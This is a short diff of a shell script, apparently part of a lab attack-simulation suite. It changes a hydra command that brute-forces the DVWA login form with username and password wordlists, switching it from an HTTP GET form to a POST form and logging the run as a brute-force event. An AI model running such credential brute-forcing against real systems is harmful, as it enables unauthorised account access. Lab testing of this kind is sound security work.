@@ -17,7 +17,7 @@ PASSLIST="${PASSLIST:-/lab/wordlists/passwords.txt}"
 
 echo "[S5] Brute force login DVWA di $TARGET"
 timeout 180 hydra -I -t 4 -L "$USERLIST" -P "$PASSLIST" -s 80 -f "$TARGET" \
-  http-get-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" \
+  http-post-form "/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" \
   >/dev/null 2>&1 || true
 
 log_run "bf-$(date +%s)" "brute_force" "medium" "hydra" \
